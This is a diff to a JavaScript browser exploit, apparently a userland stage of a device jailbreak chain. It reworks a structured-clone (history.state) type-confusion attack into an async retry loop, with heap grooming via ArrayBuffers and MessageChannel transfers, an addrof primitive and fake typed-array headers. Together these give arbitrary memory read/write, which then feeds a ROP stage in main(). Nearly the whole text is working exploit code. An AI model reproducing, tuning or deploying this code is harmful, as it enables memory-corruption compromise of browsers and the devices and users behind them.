@@ -384,7 +384,7 @@ var arw = {
   leak_addr: undefined,
   master: new Uint32Array(8),
   victim: new DataView(new ArrayBuffer(0x40)),
-  init: function() {
+  init: async function() {
     logger.info('Initiate ARW...');
 
     // === PROXY-BASED ADDROF (from wobkot userland.js) ===
@@ -421,15 +421,17 @@ var arw = {
     if (test_addrs[0].eq(0)) throw new Error('addrof returned null !!');
     logger.info('addrof works !!');
 
-    // === CORE.JS SSV CONFUSION + CARRIER R/W ===
-    // Replaces wobkot fakeobj + master/victim approach.
-    // Uses duplicate-reference SSV confusion with a large carrier to get
-    // byte-level R/W through a confused Uint8Array candidate.
+    // === ASYNC SSV CONFUSION + CARRIER R/W ===
+    // Core.js approach: each attempt rebuilds everything from scratch.
+    // The carrier is a TEMPORARY allocation — built after replaceState,
+    // then FREED before history.state. Its purpose is heap shifting.
+    // setTimeout delays allow GC to actually free the carrier memory.
 
-    // --- helpers ---
+    // --- helpers (persistent across attempts) ---
     var _scratchBits = new ArrayBuffer(8);
     var _scratchBytes = new Uint8Array(_scratchBits);
     var _scratchWords = new Uint32Array(_scratchBits);
+    var _scratchF64 = new Float64Array(_scratchBits);
     function _u32at(b, o) { return b[o] + b[o+1]*0x100 + b[o+2]*0x10000 + b[o+3]*0x1000000; }
     function _lo48(b, o) { return b[o] + b[o+1]*0x100 + b[o+2]*0x10000 + b[o+3]*0x1000000 + b[o+4]*0x100000000 + b[o+5]*0x10000000000; }
     function _rdBytes(d, s, n) { for (var i = 0; i < n; i++) d[i] = s[i]; }
@@ -437,79 +439,21 @@ var arw = {
     function _sameBytes(a, b, n) { for (var i = 0; i < n; i++) if (a[i] !== b[i]) return false; return true; }
     function _hexN(v) { return '0x' + v.toString(16); }
 
-    var RW_BUF_SZ = 0x100; // 256 bytes
-    var CELL_SZ = 0x30;    // 48 bytes
+    var RW_BUF_SZ = 0x100;
+    var CELL_SZ = 0x30;
     var IDENT_OFF = 0x20;
+    var CARRIER_SLOTS = 250000;
 
-    // encoded header: makes confused reference look like Uint8Array to JSC
     var _ehRaw = new ArrayBuffer(8);
     var _ehU32 = new Uint32Array(_ehRaw);
     var _ehF64 = new Float64Array(_ehRaw);
     _ehU32[0] = 0x00004250; _ehU32[1] = 0x01062800;
     var encodedHdr = _ehF64[0];
 
-    // R/W buffer + views
-    var rwBuffer = new ArrayBuffer(RW_BUF_SZ);
-    var rwView = new Uint8Array(rwBuffer);
-    var rwMirror = new Uint8Array(rwBuffer);
-    rwMirror[0] = 0x3c;
-
     var identMagic = new Uint8Array([0x5a, 0xa5, 0xc3, 0x3c, 0xde, 0xad, 0xbe, 0xef]);
     var identBytes = new Uint8Array(8);
     var rwHdr = new Uint8Array(CELL_SZ);
 
-    // fakeHost: inline properties encode the confused Uint8Array structure
-    var lengthWord = { keep: 0x51515151 };
-    var fakeHost = { q0: encodedHdr, q1: 1.1, q2: rwView, q3: lengthWord, q4: 2.2, q5: 3.3 };
-    delete fakeHost.q1; delete fakeHost.q4; delete fakeHost.q5;
-
-    var nativeTarget = function nativeTargetFunc() { return 42; };
-    var anchorEl = document.createElement('textarea');
-    var targetHolder = {
-      q0: nativeTarget, q1: anchorEl,
-      q2: { marker: 0x4d41524b }, q3: { marker: 0x4d41524c },
-      q4: { marker: 0x484f4c44 }, q5: { marker: 0x47554152 }
-    };
-
-    // --- get addresses via proxy addrof (before SSV serialization) ---
-    var cjAddrs = addrof(fakeHost, targetHolder, arw.leak);
-    var hostAddr = cjAddrs[0], targetAddr = cjAddrs[1], leakAddr = cjAddrs[2];
-    var hostN = hostAddr.lo + hostAddr.hi * 0x100000000;
-    var targetN = targetAddr.lo + targetAddr.hi * 0x100000000;
-    var fakeAddr = hostN + 0x10;
-    var leakN = leakAddr.lo + leakAddr.hi * 0x100000000;
-    arw.leak_addr = leakAddr;
-    logger.debug('host=' + hostAddr + ' target=' + targetAddr + ' fake=' + _hexN(fakeAddr));
-    logger.debug('leak_addr=' + leakAddr);
-
-    // --- serialize SSV graph ONCE (before carrier!) ---
-    // The carrier must be built AFTER replaceState to create a heap layout
-    // change between serialize and deserialize — this is what triggers confusion.
-    logger.info('Serializing SSV graph...');
-    var _ssvFillers = new Array(0xfffd);
-    for (var i = 0; i < _ssvFillers.length; i++) _ssvFillers[i] = {};
-    var _ssvRef = { marker: 0x51515151 };
-    var _ssvOuter = new Array(0x10000);
-    _ssvOuter[0] = _ssvFillers;
-    _ssvOuter[1] = _ssvRef;
-    _ssvOuter[2] = _ssvRef; // duplicate reference!
-    _ssvOuter[0xffff] = -64000;
-    history.replaceState(_ssvOuter, '');
-    _ssvOuter = null; _ssvFillers = null; _ssvRef = null;
-    logger.info('SSV graph serialized');
-
-    // --- carrier (built AFTER replaceState to shift heap!) ---
-    var CARRIER_SLOTS = 400000;
-    logger.info('Building carrier (' + CARRIER_SLOTS + ' slots = ' + (CARRIER_SLOTS*8/1024/1024).toFixed(1) + 'MB)...');
-    var carrier = function carrierFunc() { return 7; };
-    for (var ci = 0; ci < CARRIER_SLOTS; ci++) carrier[ci] = 0;
-    for (var i = 0; i < 8; i++) rwView[IDENT_OFF + i] = identMagic[i];
-    carrier[0] = fakeHost; carrier[1] = targetHolder;
-    carrier[2] = fakeHost; carrier[3] = targetHolder;
-    logger.info('Carrier built (heap shifted)');
-
-    // --- aimCarrier / restoreCarrier ---
-    var rwOrigVec = 0;
     function aimCarrier(cand, address) {
       var high = Math.floor(address / 0x100000000);
       _scratchWords[0] = (address - high * 0x100000000) >>> 0;
@@ -520,166 +464,237 @@ var arw = {
       for (var i = 0; i < 8; i++) cand[0x10 + i] = rwHdr[0x10 + i];
     }
 
-    // --- sweep configs (from core.js) ---
     var SWEEP_CFGS = [
       { bfly: 0x060000, early: 0x060000, final: 0x080010, pred: 0x060000 },
       { bfly: 0x040000, early: 0x060000, final: 0x080010, pred: 0x060000 },
       { bfly: 0x020000, early: 0x060000, final: 0x080010, pred: 0x060000 },
       { bfly: 0x080000, early: 0x060000, final: 0x080010, pred: 0x060000 },
       { bfly: 0x100000, early: 0x060000, final: 0x080010, pred: 0x060000 },
-      { bfly: 0x200000, early: 0x060000, final: 0x080010, pred: 0x060000 },
       { bfly: 0x060000, early: 0x040000, final: 0x080010, pred: 0x060000 },
       { bfly: 0x060000, early: 0x100000, final: 0x080010, pred: 0x060000 },
       { bfly: 0x060000, early: 0x060000, final: 0x040000, pred: 0x060000 },
       { bfly: 0x060000, early: 0x060000, final: 0x100000, pred: 0x060000 },
-      { bfly: 0x060000, early: 0x060000, final: 0x200000, pred: 0x060000 },
       { bfly: 0x080000, early: 0x080000, final: 0x100000, pred: 0x080000 },
-      { bfly: 0x100000, early: 0x100000, final: 0x100000, pred: 0x100000 },
-      { bfly: 0x200000, early: 0x100000, final: 0x200000, pred: 0x100000 },
       { bfly: 0x040000, early: 0x040000, final: 0x040000, pred: 0x040000 },
       { bfly: 0x020000, early: 0x020000, final: 0x020000, pred: 0x020000 },
       { bfly: 0x010000, early: 0x010000, final: 0x020000, pred: 0x010000 },
-      { bfly: 0x500000, early: 0x200000, final: 0x400000, pred: 0x200000 },
       { bfly: 0x060000, early: 0x060000, final: 0x080010, pred: 0x100000 },
       { bfly: 0x060000, early: 0x060000, final: 0x080010, pred: 0x200000 },
     ];
 
-    // --- single attempt ---
+    var MAX_ATTEMPTS = 50;
     var liveCandidate = null;
-    var MAX_ATTEMPTS = 40;
+    var rwOrigVec = 0;
+    var rwBuffer, rwView, rwMirror;
+    var fakeHost, lengthWord, targetHolder;
+    var hostN, targetN, fakeAddr, leakN;
+    var barrierDiv = null;
+    try {
+      barrierDiv = document.createElement('div');
+      barrierDiv.style.cssText = 'position:absolute;left:-9999px;top:0';
+      document.body.appendChild(barrierDiv);
+    } catch(e) {}
 
-    function attemptConfusion(attemptNum) {
-      var sw = SWEEP_CFGS[attemptNum % SWEEP_CFGS.length];
-      var DRAIN_N = 8, DRAIN_SZ = 0x4000;
+    // Each attempt is fully independent — rebuilds from scratch
+    function runSingleAttempt(attemptNum) {
+      return new Promise(function(resolve) {
+        var sw = SWEEP_CFGS[attemptNum % SWEEP_CFGS.length];
+        logger.debug('attempt ' + (attemptNum+1) + '/' + MAX_ATTEMPTS + ' (sweep=' + (attemptNum % SWEEP_CFGS.length) + ')...');
 
-      // SSV graph already serialized via replaceState above.
-      // Each history.state re-deserializes from the stored buffer.
-      // The carrier (built after replaceState) shifts the heap layout,
-      // which is what triggers the duplicate-reference confusion.
+        // Phase A: build objects + SSV graph + replaceState (no carrier yet)
+        rwBuffer = new ArrayBuffer(RW_BUF_SZ);
+        rwView = new Uint8Array(rwBuffer);
+        rwMirror = new Uint8Array(rwBuffer);
+        rwMirror[0] = 0x3c;
+        lengthWord = { keep: 0x51515151 };
+        fakeHost = { q0: encodedHdr, q1: 1.1, q2: rwView, q3: lengthWord, q4: 2.2, q5: 3.3 };
+        delete fakeHost.q1; delete fakeHost.q4; delete fakeHost.q5;
+        var natTarget = function natTargetFunc() { return 42; };
+        var anchor = document.createElement('textarea');
+        targetHolder = {
+          q0: natTarget, q1: anchor,
+          q2: { marker: 0x4d41524b }, q3: { marker: 0x4d41524c },
+          q4: { marker: 0x484f4c44 }, q5: { marker: 0x47554152 }
+        };
 
-      // Groom heap (varies per attempt via sweep config)
-      var keepAlive = new Array(DRAIN_N + 10);
-      var ki = 0;
+        // Proxy addrof to get addresses
+        var addrs = addrof(fakeHost, targetHolder, arw.leak);
+        var hA = addrs[0], tA = addrs[1], lA = addrs[2];
+        hostN = hA.lo + hA.hi * 0x100000000;
+        targetN = tA.lo + tA.hi * 0x100000000;
+        fakeAddr = hostN + 0x10;
+        leakN = lA.lo + lA.hi * 0x100000000;
+        arw.leak_addr = lA;
+        if (attemptNum === 0) logger.debug('host=' + hA + ' target=' + tA + ' fake=' + _hexN(fakeAddr));
 
-      var ch = new MessageChannel();
-      ch.port2.close();
+        // Build SSV graph + serialize
+        var fillers = new Array(0xfffd);
+        for (var i = 0; i < fillers.length; i++) fillers[i] = {};
+        var refTarget = { marker: 0x51515151 };
+        var outer = new Array(0x10000);
+        outer[0] = fillers;
+        outer[1] = refTarget;
+        outer[2] = refTarget;
+        outer[0xffff] = -64000;
+        history.replaceState(outer, '');
+        outer = null; fillers = null; refTarget = null;
 
-      for (var i = 0; i < DRAIN_N; i++) keepAlive[ki++] = new ArrayBuffer(DRAIN_SZ);
+        // Phase B: build carrier AFTER replaceState (shifts heap)
+        var carrier = function carrierFn() { return 7; };
+        for (var ci = 0; ci < CARRIER_SLOTS; ci++) carrier[ci] = 0;
+        for (i = 0; i < 8; i++) rwView[IDENT_OFF + i] = identMagic[i];
+        carrier[0] = fakeHost; carrier[1] = targetHolder;
+        carrier[2] = fakeHost; carrier[3] = targetHolder;
 
-      var slab = new ArrayBuffer(0x100000);
-      ch.port1.postMessage(0, [slab]);
-      slab = null;
+        // Phase C: FREE carrier — make it eligible for GC
+        carrier = null;
 
-      var bflyH1 = new ArrayBuffer(sw.bfly);
-      var bflyH2 = new ArrayBuffer(sw.bfly);
-      var sep = new ArrayBuffer(0x4000);
-      var earlyH = new ArrayBuffer(sw.early);
-      var guard = new ArrayBuffer(0x18000);
-      var pred = new ArrayBuffer(sw.pred);
-      var finalH = new ArrayBuffer(sw.final);
+        // Phase D: after delay, GC runs, then groom + deserialize
+        setTimeout(function() {
+          try {
+            // Critical barrier: force layout/GC activity
+            if (barrierDiv) {
+              barrierDiv.textContent = 'SSV-' + attemptNum;
+              void barrierDiv.offsetWidth;
+            }
+            try { void new Blob(['barrier'], { type: 'text/plain' }); } catch(e) {}
 
-      // Fill predecessor with fakeAddress
-      var predW = new Uint32Array(pred);
-      var fakeLo = (fakeAddr & 0xffffffff) >>> 0;
-      var fakeHi = Math.floor(fakeAddr / 0x100000000);
-      for (i = 0; i < predW.length; i += 2) { predW[i] = fakeLo; predW[i+1] = fakeHi; }
+            // Grooming
+            var keepAlive = new Array(20);
+            var ki = 0;
+            var ch = new MessageChannel();
+            ch.port2.close();
 
-      keepAlive[ki++] = sep;
-      keepAlive[ki++] = guard;
-      keepAlive[ki++] = pred;
+            for (i = 0; i < 4; i++) keepAlive[ki++] = new ArrayBuffer(0x4000);
 
-      // Free holes to create gaps for deserialization
-      ch.port1.postMessage(0, [bflyH1, bflyH2, earlyH, finalH]);
+            var slab = new ArrayBuffer(0x10000);
+            ch.port1.postMessage(0, [slab]);
+            slab = null;
 
-      // Deserialize (re-reads from same serialized buffer each time)
-      var result = null;
-      try { result = history.state; } catch(e) {
-        return { ok: false, reason: 'deserialize-error: ' + e.message };
-      }
+            var bH1 = new ArrayBuffer(sw.bfly);
+            var bH2 = new ArrayBuffer(sw.bfly);
+            var sep = new ArrayBuffer(0x4000);
+            var earlyH = new ArrayBuffer(sw.early);
+            var guard = new ArrayBuffer(0x18000);
+            var pred = new ArrayBuffer(sw.pred);
+            var finalH = new ArrayBuffer(sw.final);
 
-      var arrLen = result.length;
-      if (result[1] === result[2]) {
-        result = null;
-        return { ok: false, reason: 'dup=true len=' + arrLen };
-      }
+            var predW = new Uint32Array(pred);
+            var fakeLo = (fakeAddr & 0xffffffff) >>> 0;
+            var fakeHi = Math.floor(fakeAddr / 0x100000000);
+            for (i = 0; i < predW.length; i += 2) { predW[i] = fakeLo; predW[i+1] = fakeHi; }
 
-      // Confusion fired!
-      var cand = result[2];
-      result[2] = undefined;
-      result = null;
+            keepAlive[ki++] = sep;
+            keepAlive[ki++] = guard;
+            keepAlive[ki++] = pred;
 
-      // Read candidate header
-      rwHdr.fill(0);
-      try { _rdBytes(rwHdr, cand, CELL_SZ); } catch(e) {
-        return { ok: false, reason: 'read-threw: ' + e.message };
-      }
+            ch.port1.postMessage(0, [bH1, bH2, earlyH, finalH]);
 
-      var sid = _u32at(rwHdr, 0);
-      var bfly = _lo48(rwHdr, 8);
-      rwOrigVec = _lo48(rwHdr, 0x10);
-      var rwLen = _u32at(rwHdr, 0x18);
+            // Deserialize
+            var result = null;
+            try { result = history.state; } catch(e) {
+              history.replaceState(null, '');
+              resolve({ ok: false, reason: 'deserialize-error: ' + e.message });
+              return;
+            }
 
-      logger.debug('cand sid=' + _hexN(sid) + ' bfly=' + _hexN(bfly) + ' vec=' + _hexN(rwOrigVec) + ' len=' + _hexN(rwLen));
+            var arrLen = result.length;
+            if (result[1] === result[2]) {
+              result = null;
+              history.replaceState(null, '');
+              resolve({ ok: false, reason: 'dup=true len=' + arrLen });
+              return;
+            }
 
-      var hdrOK = sid >= 0x100 && sid < 0x08000000 &&
-        rwHdr[4] === 0 && (rwHdr[7] === 0 || rwHdr[7] === 1) &&
-        bfly > 0x100000000 && bfly % 8 === 0 &&
-        rwOrigVec > 0x100000000 && rwOrigVec % 8 === 0 &&
-        rwLen === RW_BUF_SZ &&
-        rwHdr[0x0e] === 0 && rwHdr[0x0f] === 0 &&
-        rwHdr[0x16] === 0 && rwHdr[0x17] === 0;
+            // Confusion fired!
+            logger.info('CONFUSION FIRED on attempt ' + (attemptNum+1) + '! arrLen=' + arrLen);
+            var cand = result[2];
+            result[2] = undefined;
+            result = null;
 
-      if (!hdrOK) {
-        var allZ = _allZero(rwHdr, 0, CELL_SZ);
-        return { ok: false, reason: (allZ ? 'zero-hdr' : 'hdr-fail') +
-          ' sid=' + _hexN(sid) + ' vec=' + _hexN(rwOrigVec) + ' len=' + _hexN(rwLen) };
-      }
+            rwHdr.fill(0);
+            try { _rdBytes(rwHdr, cand, CELL_SZ); } catch(e) {
+              history.replaceState(null, '');
+              resolve({ ok: false, reason: 'read-threw: ' + e.message });
+              return;
+            }
 
-      // Identity proof: aim at rwOrigVec+IDENT_OFF, read through rwView, compare with identMagic
-      aimCarrier(cand, rwOrigVec + IDENT_OFF);
-      _rdBytes(identBytes, rwView, 8);
-      restoreCarrier(cand);
-      var idOK = _sameBytes(identBytes, identMagic, 8) && rwView[0] === 0x3c;
+            var sid = _u32at(rwHdr, 0);
+            var bfly = _lo48(rwHdr, 8);
+            rwOrigVec = _lo48(rwHdr, 0x10);
+            var rwLen = _u32at(rwHdr, 0x18);
+            logger.debug('cand sid=' + _hexN(sid) + ' bfly=' + _hexN(bfly) + ' vec=' + _hexN(rwOrigVec) + ' len=' + _hexN(rwLen));
 
-      if (!idOK) {
-        return { ok: false, reason: 'identity-fail magic=' + identBytes[0].toString(16) + ' rw0=' + rwView[0] };
-      }
+            var hdrOK = sid >= 0x100 && sid < 0x08000000 &&
+              rwHdr[4] === 0 && (rwHdr[7] === 0 || rwHdr[7] === 1) &&
+              bfly > 0x100000000 && bfly % 8 === 0 &&
+              rwOrigVec > 0x100000000 && rwOrigVec % 8 === 0 &&
+              rwLen === RW_BUF_SZ &&
+              rwHdr[0x0e] === 0 && rwHdr[0x0f] === 0 &&
+              rwHdr[0x16] === 0 && rwHdr[0x17] === 0;
 
-      // Upgrade header flags (remove 2 from flags byte to stabilize)
-      for (i = 0; i < 8; i++) _scratchBytes[i] = rwHdr[i];
-      if (_scratchBytes[6] >= 2) _scratchBytes[6] -= 2;
-      else { _scratchBytes[6] = (_scratchBytes[6] + 0x100 - 2) & 0xff; _scratchBytes[7] = (_scratchBytes[7] - 1) & 0xff; }
-      var upgHdrBuf = new ArrayBuffer(8);
-      new Uint8Array(upgHdrBuf).set(_scratchBytes);
-      var upgHdr = new Float64Array(upgHdrBuf)[0];
-      if (upgHdr !== upgHdr || upgHdr === Infinity || upgHdr === -Infinity) {
-        restoreCarrier(cand);
-        return { ok: false, reason: 'hdr-inf' };
-      }
-      fakeHost.q0 = upgHdr;
+            if (!hdrOK) {
+              var allZ = _allZero(rwHdr, 0, CELL_SZ);
+              history.replaceState(null, '');
+              resolve({ ok: false, reason: (allZ ? 'zero-hdr' : 'hdr-fail') +
+                ' sid=' + _hexN(sid) + ' vec=' + _hexN(rwOrigVec) + ' len=' + _hexN(rwLen) });
+              return;
+            }
 
-      // Verify by reading targetHolder through carrier
-      aimCarrier(cand, targetN);
-      var holderSID = _u32at(rwView, 0);
-      var nativeAddr = _lo48(rwView, 0x10);
-      var anchorAddr = _lo48(rwView, 0x18);
-      restoreCarrier(cand);
+            // Identity proof
+            aimCarrier(cand, rwOrigVec + IDENT_OFF);
+            _rdBytes(identBytes, rwView, 8);
+            restoreCarrier(cand);
+            var idOK = _sameBytes(identBytes, identMagic, 8) && rwView[0] === 0x3c;
+            if (!idOK) {
+              history.replaceState(null, '');
+              resolve({ ok: false, reason: 'identity-fail' });
+              return;
+            }
 
-      if (holderSID < 0x100 || holderSID >= 0x08000000 || nativeAddr < 0x100000000 || anchorAddr < 0x100000000) {
-        return { ok: false, reason: 'holder-fail sid=' + _hexN(holderSID) + ' nat=' + _hexN(nativeAddr) };
-      }
+            // Upgrade header
+            for (i = 0; i < 8; i++) _scratchBytes[i] = rwHdr[i];
+            if (_scratchBytes[6] >= 2) _scratchBytes[6] -= 2;
+            else { _scratchBytes[6] = (_scratchBytes[6] + 0x100 - 2) & 0xff; _scratchBytes[7] = (_scratchBytes[7] - 1) & 0xff; }
+            var upgHdr = _scratchF64[0];
+            if (upgHdr !== upgHdr || upgHdr === Infinity || upgHdr === -Infinity) {
+              restoreCarrier(cand);
+              history.replaceState(null, '');
+              resolve({ ok: false, reason: 'hdr-inf' });
+              return;
+            }
+            fakeHost.q0 = upgHdr;
 
-      liveCandidate = cand;
-      return { ok: true, sid: sid, vec: rwOrigVec };
+            // Verify via targetHolder
+            aimCarrier(cand, targetN);
+            var holderSID = _u32at(rwView, 0);
+            var nativeAddr = _lo48(rwView, 0x10);
+            var anchorAddr = _lo48(rwView, 0x18);
+            restoreCarrier(cand);
+
+            if (holderSID < 0x100 || holderSID >= 0x08000000 || nativeAddr < 0x100000000 || anchorAddr < 0x100000000) {
+              history.replaceState(null, '');
+              resolve({ ok: false, reason: 'holder-fail sid=' + _hexN(holderSID) });
+              return;
+            }
+
+            history.replaceState(null, '');
+            liveCandidate = cand;
+            resolve({ ok: true, sid: sid, vec: rwOrigVec });
+          } catch(e) {
+            try { history.replaceState(null, ''); } catch(e2) {}
+            resolve({ ok: false, reason: 'threw: ' + e.message });
+          }
+        }, 100); // 100ms delay for GC to free carrier
+      });
     }
 
-    // --- retry loop ---
-    logger.info('Starting SSV confusion (carrier approach, up to ' + MAX_ATTEMPTS + ' attempts)...');
+    // --- async retry loop ---
+    logger.info('Starting SSV confusion (async, up to ' + MAX_ATTEMPTS + ' attempts)...');
     var confResult = null;
     for (var attempt = 0; attempt < MAX_ATTEMPTS; attempt++) {
-      logger.debug('attempt ' + (attempt+1) + '/' + MAX_ATTEMPTS + ' (sweep=' + (attempt % SWEEP_CFGS.length) + ')...');
       try {
-        confResult = attemptConfusion(attempt);
+        confResult = await runSingleAttempt(attempt);
       } catch(e) {
         logger.debug('attempt ' + (attempt+1) + ' threw: ' + e.message);
         confResult = { ok: false, reason: 'threw: ' + e.message };
@@ -689,9 +704,9 @@ var arw = {
         break;
       }
       logger.debug('attempt ' + (attempt+1) + ': ' + confResult.reason);
+      // 750ms delay between attempts for heap to settle
+      await new Promise(function(r) { setTimeout(r, 750); });
     }
-    // Clean up serialized SSV state
-    history.replaceState(null, '');
 
     if (!confResult || !confResult.ok) {
       throw new Error('SSV confusion FAILED after ' + MAX_ATTEMPTS + ' attempts. Last: ' + (confResult ? confResult.reason : 'null'));
@@ -1833,7 +1848,7 @@ async function main() {
 
     // Phase 1: Userland exploit
     logger.info('=== PHASE 1: USERLAND ===');
-    arw.init();
+    await arw.init();
     rop.init();
     var pid = fn.getpid.invoke();
     logger.info('pid: ' + pid);
